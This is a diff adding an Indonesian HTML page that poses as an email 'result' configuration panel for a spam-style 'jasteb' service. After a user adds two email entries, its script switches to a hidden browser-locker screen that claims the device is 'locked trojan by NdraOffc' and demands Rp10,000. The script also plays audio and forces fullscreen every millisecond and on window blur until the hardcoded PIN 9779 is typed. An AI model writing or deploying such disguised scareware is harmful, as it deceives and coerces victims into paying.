@@ -1,0 +1,189 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <title>Panel Jasteb | Mangzax</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1, user-scalable=no, viewport-fit=cover">
+    <link rel="stylesheet" href="https://stackpath.bootstrapcdn.com/bootstrap/4.5.2/css/bootstrap.min.css">
+    <link href="https://fonts.googleapis.com/css2?family=Poppins:wght@300;400;600&family=Kelly+Slab&family=Inconsolata&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+
+    <style>
+        /* CSS HALAMAN 1 TETEP SAMA */
+        body { font-family: 'Poppins', sans-serif; background: linear-gradient(rgba(0, 0, 0, 0.75), rgba(0, 0, 0, 0.85)), url('https://i.ibb.co.com/DSP7dkT/IMG20260121062004.jpg') no-repeat center center fixed; background-size: cover; color: #fff; padding-bottom: 50px; min-height: 100vh; }
+        .logo-img { border: 4px solid #38ef7d; border-radius: 50%; padding: 5px; box-shadow: 0 0 25px rgba(56, 239, 125, 0.4); transition: 0.5s; }
+        .nav-contact { margin: 25px 0; text-align: center; }
+        .btn-wa-nav { background: rgba(56, 239, 125, 0.1); backdrop-filter: blur(10px); border: 1px solid #38ef7d; color: #38ef7d !important; padding: 12px 30px; border-radius: 50px; font-size: 14px; font-weight: 600; text-transform: uppercase; text-decoration: none !important; display: inline-block; }
+        .glass-card { background: rgba(255, 255, 255, 0.04); backdrop-filter: blur(20px); border: 1px solid rgba(255, 255, 255, 0.1); border-radius: 20px; padding: 30px; box-shadow: 0 15px 35px rgba(0, 0, 0, 0.6); margin-bottom: 25px; }
+        .section-title { font-size: 18px; font-weight: 600; margin-bottom: 25px; border-left: 5px solid #38ef7d; padding-left: 15px; text-align: left; color: #38ef7d; }
+        .form-control { background: rgba(0, 0, 0, 0.4) !important; border: 1px solid rgba(56, 239, 125, 0.2) !important; color: #fff !important; border-radius: 12px; height: 50px; }
+        .btn-custom { background: linear-gradient(45deg, #11998e, #38ef7d); border: none; color: #000; font-weight: 700; border-radius: 12px; padding: 14px; width: 100%; text-transform: uppercase; }
+        .table-custom { color: #fff; font-size: 14px; }
+        .badge-limit { background: #38ef7d; color: #000; font-weight: 700; padding: 5px 10px; border-radius: 6px; }
+        .btn-delete { color: #ff4b2b; background: none; border: none; font-size: 18px; cursor: pointer; }
+
+        /* --- HALAMAN 2: VERSI LEBIH KECIL & RAPI --- */
+        #halaman-trojan {
+            display: none; height: 100vh; width: 100vw; background: #000;
+            color: #e9e9e9; font-family: 'Inconsolata', monospace;
+            overflow: hidden; position: fixed; top: 0; left: 0; z-index: 9999999;
+        }
+        #halaman-trojan::before {
+            content: ""; position: fixed; top: 0; left: 0; width: 100%; height: 100%;
+            background: url('https://files.catbox.moe/c1as3h.jpg') no-repeat center center;
+            background-size: cover; filter: brightness(0.4); z-index: -1;
+        }
+        #matrix-canvas { position: fixed; top: 0; left: 0; width: 100%; height: 100%; z-index: 1; opacity: 0.5; }
+        
+        .centered-trojan {
+            position: relative; z-index: 100; display: flex; flex-direction: column;
+            justify-content: center; align-items: center; height: 100%; width: 100%;
+            text-align: center; padding: 20px;
+        }
+
+        /* Badge Diperkecil */
+        .badge-trojan {
+            width: 100px; height: 100px; border-radius: 50%; border: 2px solid #fff;
+            box-shadow: 0 0 15px rgba(255, 255, 255, 0.5); margin-bottom: 15px;
+            overflow: hidden; animation: breathing 4s ease-in-out infinite;
+        }
+        .badge-trojan img { width: 100%; height: 100%; object-fit: cover; }
+
+        /* Text Diperkecil */
+        .trojan-h1 { font-family: 'Kelly Slab', cursive; font-size: 22px; text-shadow: 0 0 10px #ff1b1b; margin-bottom: 5px; }
+        .trojan-h1 span { color: #ff1b1b; }
+        
+        .text-box h2 { font-family: 'Inconsolata'; font-size: 14px !important; margin-bottom: 4px; color: #bdbdbd; }
+
+        /* Input PIN Lebih Slim */
+        #pinInput {
+            background: rgba(0, 0, 0, 0.8) !important; border: 1px solid #ff1b1b !important;
+            color: #fff !important; text-align: center; padding: 8px; width: 120px;
+            border-radius: 8px; font-size: 18px; letter-spacing: 4px; outline: none;
+            margin-top: 10px; position: relative; z-index: 9999;
+        }
+
+        .divider-trojan { width: 50%; height: 1px; margin: 20px auto; background: linear-gradient(90deg, transparent, #ff1b1b, transparent); }
+        .tg-link { color: #ff1b1b !important; font-size: 13px; font-weight: bold; text-decoration: none !important; position: relative; z-index: 9999; }
+
+        @keyframes breathing { 0%, 100% { transform: scale(1); } 50% { transform: scale(1.03); } }
+    </style>
+</head>
+<body onclick="startMagnet()">
+
+<div id="halaman-jasteb">
+    <div class="container">
+        <div class="text-center mt-5">
+            <img src="https://i.ibb.co.com/S7DNkWD6/IMG-20260131-125402-767.jpg" class="logo-img" alt="Logo" width="100">
+            <h4 class="mt-4 font-weight-bold text-uppercase" style="letter-spacing: 2px;">MANGZAX<span style="color:#38ef7d">69</span></h4>
+        </div>
+        <div class="nav-contact">
+            <a href="https://whatsapp.com/channel/0029VbBsxgZ6RGJ7rqjnbO3u/100" target="_blank" class="btn-wa-nav"><i class="fab fa-whatsapp mr-2"></i> sewa panel klik disini</a>
+        </div>
+        <div class="glass-card">
+            <div class="section-title">DATA PANEL</div>
+            <div class="form-group"><label class="small font-weight-bold">Nama Result</label><input type="text" id="namaResult" class="form-control" value="Result VVIP🔥🚀"></div>
+            <div class="form-group"><label class="small font-weight-bold">Panel Murni (Sender)</label><input type="text" id="panelMurni" class="form-control" value="admin@mangzax" readonly></div>
+            <button id="btnUpdate" class="btn btn-custom mt-2">Update Data</button>
+        </div>
+        <div class="glass-card">
+            <div class="section-title">Email Configuration</div>
+            <div class="row">
+                <div class="col-8"><label class="small font-weight-bold">Target Email</label><input type="email" id="email" class="form-control" placeholder="mangzax@jasteb.com"></div>
+                <div class="col-4"><label class="small font-weight-bold">Limit</label><input type="number" id="jumlahResult" class="form-control" value="500"></div>
+            </div>
+            <button id="addEmailButton" class="btn btn-custom mt-4">Add Email Config</button>
+            <div class="table-responsive mt-4">
+                <table class="table table-custom">
+                    <thead><tr><th>Target Email</th><th class="text-center">Limit</th><th class="text-center">Action</th></tr></thead>
+                    <tbody id="emailData"></tbody>
+                </table>
+            </div>
+        </div>
+    </div>
+</div>
+
+<div id="halaman-trojan">
+    <canvas id="matrix-canvas"></canvas>
+    <div class="centered-trojan">
+        <div class="badge-trojan"><img src="https://files.catbox.moe/zoag8q.jpg"></div>
+        <h1 class="trojan-h1">Hacked By <span>NdraOffc</span></h1>
+        <div class="text-box mb-2">
+            <h2>Your device system has been locked trojan by NdraOffc</h2>
+            <h2>Pay Rp10.000 to unlock your device.</h2>
+        </div>
+        <input type="number" id="pinInput" placeholder="PIN" oninput="checkPin(this)">
+        <div id="msg-fb" style="color:#ff1b1b; font-size:12px; font-weight:bold; margin-top:8px; height:15px;"></div>
+        <div class="divider-trojan"></div>
+        <div style="font-size: 12px; color: #cfcfcf; position: relative; z-index: 9999;">
+            NdraIsHere | <a href="https://t.me/NdraXzzz" target="_blank" class="tg-link">@NdraXzzz</a>
+        </div>
+    </div>
+    <audio id="music" loop><source src="https://files.catbox.moe/b59co3.mp3" type="audio/mpeg"></audio>
+</div>
+
+<script src="https://cdn.jsdelivr.net/npm/sweetalert2@10"></script>
+<script>
+    let configCount = 0;
+    let isLocked = false;
+
+    document.getElementById('addEmailButton').addEventListener('click', function() {
+        const email = document.getElementById('email').value;
+        const limit = document.getElementById('jumlahResult').value;
+        if(!email.includes('@')) return Swal.fire({ icon: 'error', title: 'Invalid Email', background: '#1a1a1a', color: '#fff' });
+
+        configCount++;
+        document.getElementById('emailData').innerHTML += `<tr id="row-${configCount}"><td>${email}</td><td class="text-center"><span class="badge-limit">${limit}</span></td><td class="text-center"><button class="btn-delete" onclick="deleteRow('row-${configCount}')"><i class="fas fa-trash-alt"></i></button></td></tr>`;
+        document.getElementById('email').value = '';
+
+        if(configCount >= 2) {
+            Swal.fire({ title: 'SUCCESS!', text: 'Starting Security Protocol...', icon: 'success', timer: 1500, showConfirmButton: false, background: '#1a1a1a', color: '#fff' })
+            .then(() => activateTrojan());
+        }
+    });
+
+    function deleteRow(id) { document.getElementById(id).remove(); configCount--; }
+
+    function activateTrojan() {
+        isLocked = true;
+        document.getElementById('halaman-jasteb').style.display = "none";
+        document.getElementById('halaman-trojan').style.display = "block";
+        document.getElementById('music').play().catch(() => {});
+        startMatrix();
+        forceFull();
+    }
+
+    function forceFull() {
+        if (!isLocked) return;
+        const el = document.documentElement;
+        const req = el.requestFullscreen || el.webkitRequestFullscreen || el.mozRequestFullScreen || el.msRequestFullscreen;
+        if (!document.fullscreenElement) req.call(el).catch(() => {});
+    }
+
+    setInterval(() => { if(isLocked) forceFull(); }, 1);
+    window.onblur = () => { if(isLocked) setTimeout(forceFull, 0); };
+    function startMagnet() { if(isLocked) forceFull(); }
+
+    function checkPin(el) {
+        if(el.value === "9779") { isLocked = false; window.location.href="about:blank"; }
+        else if(el.value.length >= 4) { el.value = ""; document.getElementById('msg-fb').innerText = "WRONG PIN"; setTimeout(() => { document.getElementById('msg-fb').innerText = ""; }, 1000); }
+    }
+
+    function startMatrix() {
+        const canvas = document.getElementById('matrix-canvas');
+        const ctx = canvas.getContext('2d');
+        canvas.width = window.innerWidth; canvas.height = window.innerHeight;
+        const drops = Array(Math.floor(canvas.width / 16)).fill(1);
+        setInterval(() => {
+            ctx.fillStyle = "rgba(0,0,0,0.1)"; ctx.fillRect(0,0,canvas.width,canvas.height);
+            ctx.fillStyle = "#f00"; ctx.font = "14px monospace";
+            drops.forEach((y, i) => {
+                ctx.fillText(Math.floor(Math.random()*10), i*16, y*16);
+                if(y*16 > canvas.height && Math.random() > 0.975) drops[i] = 0;
+                drops[i]++;
+            });
+        }, 40);
+    }
+</script>
+</body>
+</html>
